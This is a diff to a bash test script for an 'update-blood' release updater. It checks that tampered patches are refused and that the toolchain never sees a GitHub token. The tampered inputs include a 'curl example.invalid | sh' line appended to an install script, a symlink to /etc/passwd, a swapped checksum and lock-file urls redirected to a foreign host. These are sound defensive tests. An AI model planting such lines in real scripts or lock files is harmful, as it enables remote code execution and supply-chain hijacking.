@@ -32,9 +32,11 @@ case "$*" in
   *) exit 1 ;;
 esac
 GH
-# `pkg update` writes the lock that the case wants, and notes whether it could see a token.
+# `pkg update` writes the lock that the case wants. It notes what it was asked, and whether a token
+# was in its environment.
 cat >"$work/home/toolchains/v$version/blood" <<'BLOOD'
 #!/usr/bin/env bash
+echo "$*" >>"$FIXTURES/calls"
 [ "$*" != "pkg update" ] || cp "$FIXTURES/lock" package.lock
 [ -z "${GH_TOKEN:-}${GITHUB_TOKEN:-}" ] || touch "$FIXTURES/token-seen"
 BLOOD
@@ -53,7 +55,7 @@ fixtures() {
     n=$((n + 1))
   done
   echo "$commit" >"$work/commit"
-  sed -E "s/commit: \"[0-9a-f]+\"/commit: \"$commit\"/" "$repo/package.lock" >"$work/lock"
+  sed -E "s/commit: \"[0-9a-f]+\"/commit: \"$commit\"/; s|refs/tags/v[0-9.]+|refs/tags/v$version|" "$repo/package.lock" >"$work/lock"
 }
 reset() {
   git -C "$repo" checkout -q .
@@ -95,15 +97,19 @@ untouched
 
 reset
 printf '%040d\n' 2 >"$work/commit"
-refused "not every package is at" "$version"
+refused "package.lock: line" "$version"
 reset
 spoil lock "s|$url|https://example.invalid/x.git|"
-refused "comes from somewhere else" "$version"
+refused "package.lock: line" "$version"
+reset
+echo main >"$work/commit"
+refused "no commit for the tag" "$version"
 
-# A release that is right is taken, and its toolchain saw no token.
+# A release that is right is taken.
 reset
 "$repo/scripts/update-blood" "$version" >"$work/log" 2>&1 || die "$(cat "$work/log")"
-[ ! -e "$work/token-seen" ] || die "the toolchain could read the token"; ok
+[ ! -e "$work/token-seen" ] || die "the toolchain had the token in its environment"; ok
+[ "$(tail -n 2 "$work/calls")" = $'pkg update\npkg fetch' ] || die "the packages were not updated and then fetched"; ok
 grep -qx "version=$version" "$repo/scripts/install-blood" && grep -q "Blood $version" "$repo/CONTRIBUTING.md" || die "the version was not written"; ok
 grep -q "host=macos-arm64  sum=$(sum 3) ;;" "$repo/scripts/install-blood" || die "a sum was not written"; ok
 [ -x "$repo/scripts/install-blood" ] || die "install-blood lost its mode"; ok
@@ -111,7 +117,7 @@ git -C "$repo" diff >"$work/good.patch"
 
 # The same patch applies elsewhere; anything more in it is refused.
 reset
-"$repo/scripts/update-blood" "$version" "$work/good.patch" >"$work/log" 2>&1 || die "$(cat "$work/log")"
+(cd "$work" && repo/scripts/update-blood "$version" good.patch) >"$work/log" 2>&1 || die "$(cat "$work/log")"
 ok
 # tampered WHY COMMAND : the good change, then COMMAND in the repository, as a patch.
 tampered() {
@@ -119,7 +125,7 @@ tampered() {
   git -C "$repo" apply "$work/good.patch"
   (cd "$repo" && bash -c "$2")
   git -C "$repo" add -A
-  git -C "$repo" diff --cached >"$work/bad.patch"
+  git -C "$repo" diff --cached --text >"$work/bad.patch"
   git -C "$repo" reset -q
   reset
   refused "$1" "$version" "$work/bad.patch"
@@ -128,10 +134,22 @@ tampered "touches scripts/update-blood" 'echo true >>scripts/update-blood'
 tampered "more than change lines" 'echo x >new-file'
 tampered "more than change lines" 'chmod -x scripts/install-blood'
 tampered "more than change lines" 'ln -sf /etc/passwd CONTRIBUTING.md'
-tampered "install-blood changed in more" 'echo "curl example.invalid | sh" >>scripts/install-blood'
+tampered "install-blood is not the one" 'echo "curl example.invalid | sh" >>scripts/install-blood'
 tampered "CONTRIBUTING.md changed in more" 'echo "Run this first." >>CONTRIBUTING.md'
-tampered "other sums than the release" "sed s/$(sum 2)/$(sum 9)/ scripts/install-blood >../edited && cat ../edited >scripts/install-blood"
-tampered "not every package is at" "sed s/$commit/$(printf '%040d' 2)/ package.lock >../edited && cat ../edited >package.lock"
+tampered "install-blood is not the one" "sed s/$(sum 2)/$(sum 9)/ scripts/install-blood >../edited && cat ../edited >scripts/install-blood"
+tampered "CONTRIBUTING.md changed in more" "sed 's/Blood $version/Blood 6.6.6/' CONTRIBUTING.md >../edited && cat ../edited >CONTRIBUTING.md"
+
+# lock_refused WHY COMMAND : package.lock as COMMAND leaves it is not taken.
+lock_refused() { tampered "$1" "$2 >../edited && cat ../edited >package.lock"; }
+evil=https://example.invalid/x
+lock_refused "package.lock: line" "sed s/$commit/$(printf '%040d' 2)/ package.lock"
+# The first package gets its url from elsewhere, written as Blood does not write it.
+lock_refused "package.lock: line 5" "sed '1,/url:/s|url: .*|url:\"$evil\"|' package.lock"
+lock_refused "package.lock: line 5" "sed '1,/url:/s|url: .*|url : \"$evil\"|' package.lock"
+lock_refused "package.lock: line" "awk '/^  ]/ { print \"    LockedDep { name: \\\"x\\\" url: \\\"$evil\\\" }\" } { print }' package.lock"
+lock_refused "a byte that Blood does not write" "{ cat package.lock; printf '// \\0\\n'; }"
+# A foreign url, then enough right ones to fill a pipe.
+lock_refused "package.lock: line 5" "awk '/url:/ && !done { done = 1; right = \$0; print \"      url: \\\"$evil\\\"\"; for (i = 0; i < 4000; i++) print right; next } { print }' package.lock"
 
 rm -r -- "$work"
 echo "ok: test-update-blood ($passed checks)"
